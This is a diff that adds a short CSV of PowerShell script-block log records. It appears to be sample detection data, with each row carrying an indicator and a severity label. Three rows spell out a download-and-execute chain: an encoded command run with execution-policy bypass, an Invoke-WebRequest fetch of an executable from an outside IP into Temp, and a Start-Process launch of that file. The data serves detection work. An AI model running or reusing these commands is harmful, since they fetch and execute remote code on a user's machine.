@@ -1,0 +1,5 @@
+timestamp,hostname,user,script_block_id,command,indicator,severity
+2026-06-02T08:41:13Z,WIN-MKT-024,marketing_user,SB-1001,-NoProfile -ExecutionPolicy Bypass -EncodedCommand SQBFAFgA...,Encoded PowerShell command,High
+2026-06-02T08:41:16Z,WIN-MKT-024,marketing_user,SB-1002,Invoke-WebRequest -Uri hxxp://198.51.100.77/update.dat -OutFile $env:TEMP\update.exe,External download attempt,High
+2026-06-02T08:41:20Z,WIN-MKT-024,marketing_user,SB-1003,Start-Process $env:TEMP\update.exe,Suspicious executable launched from Temp,High
+2026-06-02T09:15:01Z,WIN-FIN-011,finance_user,SB-1004,Get-Process,Administrative/benign example,Low
